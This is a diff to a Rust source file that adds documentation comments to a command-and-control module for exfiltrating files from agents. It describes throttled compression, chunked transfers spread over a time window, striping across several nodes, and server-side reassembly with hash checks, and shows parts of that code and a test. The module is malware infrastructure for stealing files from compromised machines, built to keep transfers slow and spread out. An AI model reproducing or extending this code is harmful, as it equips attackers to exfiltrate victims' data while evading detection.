@@ -1,10 +1,10 @@
-
-
-
-
-
-
-
+//! File download (exfiltration) over the C2 channels.
+//!
+//! The operator picks a file on an agent; the agent compresses it in
+//! throttled blocks, then ships the compressed bytes in chunks spread over a
+//! configurable time window. The server reassembles, verifies and writes the
+//! original file. Every timing/compression parameter is chosen by the server
+//! (per job) and travels to the agent in the control frame.
 
 use std::collections::HashMap;
 use std::fs;
@@ -44,9 +44,9 @@ fn number(value: &Value, key: &str) -> Option<u64> {
 }
 
 impl DownloadParams {
-    
-    
-    
+    /// Reads `chunkSize`, `intervalMs`, `windowMs`, `compressLevel`,
+    /// `compressBlock`, `compressDelayMs` from a control/admin frame and
+    /// clamps each to a sane range.
     pub fn from_value(value: &Value) -> Self {
         let defaults = Self::default();
         let chunk_size = number(value, "chunkSize")
@@ -88,8 +88,8 @@ impl DownloadParams {
         })
     }
 
-    
-    
+    /// Delay between two chunks so the whole transfer spans the window,
+    /// never faster than the configured interval.
     pub fn chunk_delay(&self, chunks: usize) -> Duration {
         let spread = if chunks > 1 {
             self.window_ms / chunks as u64
@@ -104,12 +104,12 @@ pub struct Prepared {
     pub name: String,
     pub original_size: u64,
     pub sha256: String,
-    
+    /// BLAKE3 of the original file: the end-to-end check after reassembly.
     pub blake3: String,
     pub compressed: Vec<u8>,
 }
 
-
+/// BLAKE3, hex encoded.
 pub fn blake3_hex(bytes: &[u8]) -> String {
     blake3::hash(bytes).to_hex().to_string()
 }
@@ -124,8 +124,8 @@ fn hex_digest(bytes: &[u8]) -> String {
         .collect()
 }
 
-
-
+/// Reads `path` and compresses it block by block, pausing between blocks so
+/// the CPU load stays low (throttled compression).
 pub fn prepare(path: &Path, params: &DownloadParams) -> std::io::Result<Prepared> {
     let data = fs::read(path)?;
     let name = path
@@ -192,9 +192,9 @@ pub struct DownloadInfo {
     pub chunks_total: usize,
     pub chunks_received: usize,
     pub sha256: Option<String>,
-    
+    /// BLAKE3 of the original file, as announced by the agent.
     pub blake3: Option<String>,
-    
+    /// Chunks whose own BLAKE3 matched the announced hash.
     pub chunks_verified: usize,
     pub saved_path: Option<String>,
     pub error: Option<String>,
@@ -228,12 +228,12 @@ impl DownloadInfo {
 struct Job {
     info: DownloadInfo,
     chunks: Vec<Option<Vec<u8>>>,
-    
+    /// Per-chunk BLAKE3 announced by the agent.
     hashes: Vec<String>,
-    
+    /// BLAKE3 of the whole original file.
     expected_blake3: String,
-    
-    
+    /// Set while one finalize pass is assembling/decompressing; a duplicate
+    /// trigger (last chunk plus dl-end) must not run a second pass.
     finishing: bool,
 }
 
@@ -371,8 +371,8 @@ impl DownloadStore {
             job.info.updated_at = now_ms();
             return false;
         }
-        
-        
+        // Several nodes may announce the same transfer (striping): a repeat
+        // begin must not wipe chunks that already arrived.
         let restarted = !(job.info.state == DownloadState::Receiving
             && job.info.chunks_total == chunks
             && job.chunks.len() == chunks);
@@ -394,7 +394,7 @@ impl DownloadStore {
         true
     }
 
-    
+    /// Stores one chunk; returns `true` once every chunk is present.
     pub fn chunk(&self, id: u64, seq: usize, data: Vec<u8>) -> Result<bool, String> {
         let mut inner = self.lock();
         let Some(job) = inner.jobs.get_mut(&id) else {
@@ -406,7 +406,7 @@ impl DownloadStore {
         let Some(slot) = job.chunks.get_mut(seq) else {
             return Err("seq-out-of-range".to_string());
         };
-        
+        // Verify every part against the hash the agent announced.
         let mut checked = false;
         if let Some(expected) = job.hashes.get(seq) {
             if !expected.is_empty() {
@@ -431,7 +431,7 @@ impl DownloadStore {
         Ok(job.info.chunks_received == job.info.chunks_total && job.info.chunks_total > 0)
     }
 
-    
+    /// Assembles, decompresses, verifies and writes the file. Blocking.
     pub fn finalize(&self, id: u64) -> Result<DownloadInfo, String> {
         let (agent, name, expected_sha, expected_blake3, total) = {
             let mut inner = self.lock();
@@ -463,9 +463,9 @@ impl DownloadStore {
                 return Err("no-such-download".to_string());
             };
             if job.chunks.iter().any(Option::is_none) || total == 0 {
-                
-                
-                
+                // A stripe may finish its share first: never treat that as a
+                // failure or poison the job. The chunk that completes the set
+                // triggers finalize again.
                 job.finishing = false;
                 return Ok(job.info.clone());
             }
@@ -479,7 +479,7 @@ impl DownloadStore {
 
         let result = (|| -> Result<Vec<u8>, String> {
             let data = decompress(&compressed).map_err(|error| format!("decompress: {error}"))?;
-            
+            // The main hash: the whole file, after every part verified.
             if !expected_blake3.is_empty() {
                 let digest = blake3_hex(&data);
                 if !c2_noise::constant_time_eq(digest.as_bytes(), expected_blake3.as_bytes()) {
@@ -658,7 +658,7 @@ mod tests {
         let job = store.create("a1", "main.bin");
         let packed = zstd::stream::encode_all(&b"hello world"[..], 3).unwrap();
         let hashes = vec![blake3_hex(&packed)];
-        
+        // Every part is fine, but the announced file hash is wrong.
         assert!(store.begin(
             job.id,
             "main.bin",
